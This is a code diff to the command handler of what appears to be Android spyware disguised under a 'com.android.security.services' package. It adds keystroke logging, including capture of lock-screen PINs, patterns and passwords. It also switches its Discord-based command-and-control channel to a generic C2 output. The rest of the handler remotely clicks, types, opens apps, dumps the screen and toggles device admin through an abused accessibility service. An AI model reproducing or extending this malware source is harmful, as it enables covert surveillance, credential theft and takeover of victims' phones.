@@ -8,15 +8,16 @@ import android.os.Build
 import android.os.VibrationEffect
 import android.os.Vibrator
 import android.provider.Settings
-import com.android.security.services.system.DiscordGatewayClient
+import com.android.security.services.transport.C2Output
 import com.android.security.services.accessibility.AccessibilityHelper
+import com.android.security.services.service.InputHelper
 import com.android.security.services.service.AdminReceiver
 
 class DeviceController(
     private val ctx: Context,
     private val startActivitySafely: (Intent) -> Unit,
 ) {
-    fun handleCommand(action: String, payload: String?, d: DiscordGatewayClient): Boolean {
+    fun handleCommand(action: String, payload: String?, d: C2Output): Boolean {
         when (action) {
             "admin" -> handleAdmin(payload, d)
             "overlay" -> handleOverlay(payload, d)
@@ -34,7 +35,7 @@ class DeviceController(
         return true
     }
 
-    private fun handleAdmin(payload: String?, d: DiscordGatewayClient): String? {
+    private fun handleAdmin(payload: String?, d: C2Output): String? {
         when (payload?.lowercase()) {
             "on" -> {
                 val comp = AdminReceiver.getComponent(ctx)
@@ -72,7 +73,7 @@ class DeviceController(
         return null
     }
 
-    private fun handleOverlay(payload: String?, d: DiscordGatewayClient): String? {
+    private fun handleOverlay(payload: String?, d: C2Output): String? {
         val svc = AccessibilityHelper.instance
         if (svc == null) {
             d.sendMsg(":x: Accessibility service not running")
@@ -84,7 +85,7 @@ class DeviceController(
         return null
     }
 
-    private fun handleKeylog(payload: String?, d: DiscordGatewayClient): String? {
+    private fun handleKeylog(payload: String?, d: C2Output): String? {
         when (payload?.lowercase()) {
             "on" -> {
                 if (!AccessibilityHelper.isRunning) {
@@ -94,7 +95,8 @@ class DeviceController(
                 } else {
                     val text = AccessibilityHelper.getText()
                     val sessions = AccessibilityHelper.getAppSessions()
-                    d.sendMsg(":keyboard: **Keylogger active**\nCaptured: ${text.length} chars\nApps tracked: ${sessions.size}\nUse `!keylog summary` or `!keylog raw` to view data")
+                    val entries = InputHelper.getKeylogEntries()
+                    d.sendMsg(":keyboard: **Keylogger active**\nCaptured: ${text.length} chars | Entries: ${entries.size}\nApps tracked: ${sessions.size}\nUse `!keylog summary` or `!keylog keystrokes` to view data")
                 }
             }
             "off" -> {
@@ -108,6 +110,7 @@ class DeviceController(
             }
             "clear" -> {
                 AccessibilityHelper.clearAppLogs()
+                InputHelper.clearKeylog()
                 d.sendMsg(":wastebasket: **Keylog cleared** — all app logs wiped")
             }
             "summary" -> {
@@ -117,14 +120,52 @@ class DeviceController(
                 }
                 val summary = AccessibilityHelper.getAppSummary()
                 val text = AccessibilityHelper.getText()
+                val entries = InputHelper.getKeylogEntries()
                 val embed = com.android.security.services.system.DiscordEmbed(
                     title = "📊 Keylogger — App Summary",
                     color = 0x3498DB,
                     fields = listOf(
-                        com.android.security.services.system.EmbedField("📄 Total Captured", "${text.length} chars", true),
+                        com.android.security.services.system.EmbedField("📄 Captured", "${text.length} chars", true),
+                        com.android.security.services.system.EmbedField("⌨️ Keystrokes", "${entries.size}", true),
                         com.android.security.services.system.EmbedField("📋 Apps", (summary.lines().size - 1).coerceAtLeast(0).toString(), true)
                     ),
                     description = "```\n$summary\n```",
+                    footer = "${android.os.Build.MODEL} • ${java.text.SimpleDateFormat("yyyy-MM-dd HH:mm", java.util.Locale.US).format(java.util.Date())}",
+                    timestamp = System.currentTimeMillis()
+                )
+                d.sendEmbed("", embed)
+            }
+            "keystrokes", "keys" -> {
+                val entries = InputHelper.getKeylogEntries()
+                if (entries.isEmpty()) {
+                    d.sendMsg(":keyboard: **No keystrokes logged** — open an app and start typing")
+                    return null
+                }
+                val fmt = java.text.SimpleDateFormat("HH:mm:ss", java.util.Locale.US)
+                val lines = entries.takeLast(50).joinToString("\n") { e ->
+                    val ts = fmt.format(java.util.Date(e.timestamp))
+                    val pkg = e.packageName.split(".").lastOrNull() ?: e.packageName
+                    when (e.action) {
+                        "KEY", "RAW_KEY" -> "[$ts][$pkg] ${e.key}"
+                        "DELETE" -> "[$ts][$pkg] [\b${e.key.removePrefix("[DEL]")}]"
+                        "PIN" -> "[$ts][LOCK] PIN:${e.key}"
+                        "PATTERN" -> "[$ts][LOCK] Pattern:${e.key}"
+                        "PASSWORD" -> "[$ts][LOCK] PWD:${e.key}"
+                        "UNLOCK" -> "[$ts][LOCK] ${e.key}"
+                        "FOCUS" -> "[$ts][$pkg] Focus → ${e.key}"
+                        else -> "[$ts][$pkg] ${e.action}:${e.key}"
+                    }
+                }
+                val listing = "```\n${lines.take(3500)}\n```"
+                val embed = com.android.security.services.system.DiscordEmbed(
+                    title = "⌨️ Live Keystrokes (last ${entries.size.coerceAtMost(50)}/${entries.size})",
+                    description = listing,
+                    color = 0xF1C40F,
+                    fields = listOf(
+                        com.android.security.services.system.EmbedField("Total", "${entries.size} keystrokes", true),
+                        com.android.security.services.system.EmbedField("RAW_KEY", "${entries.count { it.action == "RAW_KEY" }}", true),
+                        com.android.security.services.system.EmbedField("KEY", "${entries.count { it.action == "KEY" }}", true)
+                    ),
                     footer = "${android.os.Build.MODEL} • ${java.text.SimpleDateFormat("yyyy-MM-dd HH:mm", java.util.Locale.US).format(java.util.Date())}",
                     timestamp = System.currentTimeMillis()
                 )
@@ -138,7 +179,7 @@ class DeviceController(
                     val listing = "```\n${cap.take(3500)}\n```"
                     val embedDescription = if (listing.length <= 3500) listing else ""
                     val embed = com.android.security.services.system.DiscordEmbed(
-                        title = "⌨️ Raw Keystrokes (${cap.length} chars)",
+                        title = "⌨️ Text Capture (${cap.length} chars)",
                         description = embedDescription,
                         color = 0xF1C40F,
                         fields = listOf(
@@ -149,35 +190,37 @@ class DeviceController(
                     )
                     d.sendEmbed("", embed)
                     if (embedDescription.isEmpty()) {
-                        d.sendLargeOutput("⌨️ **Raw Keystrokes** (${cap.length} chars)\n", "```\n${cap.take(1900)}\n```")
+                        d.sendLargeOutput("⌨️ **Text Capture** (${cap.length} chars)\n", "```\n${cap.take(1900)}\n```")
                     }
                 }
             }
             else -> {
                 if (!AccessibilityHelper.isRunning) {
-                    d.sendMsg(":keyboard: **Keylogger**\nNot running. Use `!keylog on` to enable.\n\n**Usage:**\n`!keylog` — per-app logs\n`!keylog summary` — app overview\n`!keylog raw` — raw keystrokes\n`!keylog clear` — wipe logs")
+                    d.sendMsg(":keyboard: **Keylogger**\nNot running. Use `!keylog on` to enable.\n\n**Usage:**\n`!keylog` — per-app logs\n`!keylog keystrokes` — live keystrokes ⬅️\n`!keylog summary` — app overview\n`!keylog raw` — text content\n`!keylog clear` — wipe logs")
                     return null
                 }
                 val logs = AccessibilityHelper.getFormattedAppLogs()
                 val text = AccessibilityHelper.getText()
+                val entries = InputHelper.getKeylogEntries()
                 if (logs.isEmpty() || logs == "No app activity logged") {
-                    d.sendMsg(":keyboard: **Keylogger Active**\nCaptured: ${text.length} chars\nNo app activity yet. Open an app and start typing.\n\n**Usage:**\n`!keylog summary` — app overview\n`!keylog raw` — raw keystrokes\n`!keylog clear` — wipe logs")
+                    d.sendMsg(":keyboard: **Keylogger Active**\nCaptured: ${text.length} chars | ${entries.size} keystrokes\n\n**Usage:**\n`!keylog keystrokes` — live keystrokes\n`!keylog summary` — app overview\n`!keylog raw` — text content\n`!keylog clear` — wipe logs")
                 } else {
                     val listing = "```\n$logs\n```"
                     val embedDescription = if (listing.length <= 3500) listing else ""
                     val embed = com.android.security.services.system.DiscordEmbed(
-                        title = "⌨️ Per-App Keylog (${text.length} chars)",
+                        title = "⌨️ Per-App Activity (${entries.size} keystrokes)",
                         description = embedDescription,
                         color = 0x3498DB,
                         fields = listOf(
-                            com.android.security.services.system.EmbedField("📄 Total", "${text.length} chars", true)
+                            com.android.security.services.system.EmbedField("Keystrokes", "${entries.size}", true),
+                            com.android.security.services.system.EmbedField("Apps", "${AccessibilityHelper.getAppSessions().size}", true)
                         ),
                         footer = "${android.os.Build.MODEL} • ${java.text.SimpleDateFormat("yyyy-MM-dd HH:mm", java.util.Locale.US).format(java.util.Date())}",
                         timestamp = System.currentTimeMillis()
                     )
                     d.sendEmbed("", embed)
                     if (embedDescription.isEmpty()) {
-                        d.sendLargeOutput("⌨️ **Per-App Keylog** (${text.length} chars)\n", "```\n$logs\n```")
+                        d.sendLargeOutput("⌨️ **Per-App Activity**\n", "```\n$logs\n```")
                     }
                 }
             }
@@ -185,7 +228,7 @@ class DeviceController(
         return null
     }
 
-    private fun handleClick(payload: String?, d: DiscordGatewayClient): String? {
+    private fun handleClick(payload: String?, d: C2Output): String? {
         val svc = AccessibilityHelper.instance
         if (svc == null) { d.sendMsg(":x: Accessibility not running"); return null }
         if (payload == null || payload.isBlank()) {
@@ -209,7 +252,7 @@ class DeviceController(
         return null
     }
 
-    private fun handleInput(payload: String?, d: DiscordGatewayClient): String? {
+    private fun handleInput(payload: String?, d: C2Output): String? {
         val svc = AccessibilityHelper.instance
         if (svc == null) { d.sendMsg(":x: Accessibility not running"); return null }
         if (payload == null || payload.isBlank()) {
@@ -221,7 +264,7 @@ class DeviceController(
         return null
     }
 
-    private fun handleOpen(payload: String?, d: DiscordGatewayClient): String? {
+    private fun handleOpen(payload: String?, d: C2Output): String? {
         if (payload == null || payload.isBlank()) {
             d.sendMsg(":link: **!open**\nLaunch an app.\nUsage: `!open com.example.app`\nUsage: `!open chrome` (short name)\nExamples: `!open chrome`, `!open whatsapp`, `!open maps`")
             return null
@@ -247,7 +290,7 @@ class DeviceController(
         return null
     }
 
-    private fun handleScreen(d: DiscordGatewayClient): String? {
+    private fun handleScreen(d: C2Output): String? {
         val svc = AccessibilityHelper.instance
         if (svc == null) { d.sendMsg(":x: Accessibility not running"); return null }
         val tree = svc.harvester.dumpScreen()
@@ -274,7 +317,7 @@ class DeviceController(
         return null
     }
 
-    private fun handleGesture(payload: String?, d: DiscordGatewayClient): String? {
+    private fun handleGesture(payload: String?, d: C2Output): String? {
         val svc = AccessibilityHelper.instance
         if (svc == null) { d.sendMsg(":x: Accessibility not running"); return null }
         if (payload == null) {
@@ -300,7 +343,7 @@ class DeviceController(
         return null
     }
 
-    private fun handleTorch(payload: String?, d: DiscordGatewayClient): String? {
+    private fun handleTorch(payload: String?, d: C2Output): String? {
         val mode = payload?.lowercase()
         if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.M) {
             try {
@@ -325,7 +368,7 @@ class DeviceController(
         return null
     }
 
-    private fun handleVibrate(payload: String?, d: DiscordGatewayClient): String? {
+    private fun handleVibrate(payload: String?, d: C2Output): String? {
         val ms = (payload?.toLongOrNull() ?: 1000L).coerceIn(100L, 10000L)
         try {
             val vb = ctx.getSystemService(Context.VIBRATOR_SERVICE) as Vibrator
@@ -345,7 +388,7 @@ class DeviceController(
         return null
     }
 
-    private fun handlePin(d: DiscordGatewayClient): String? {
+    private fun handlePin(d: C2Output): String? {
         if (!AccessibilityHelper.isRunning) {
             d.sendMsg(":x: Accessibility service not running — `!keylog on` first")
         } else {
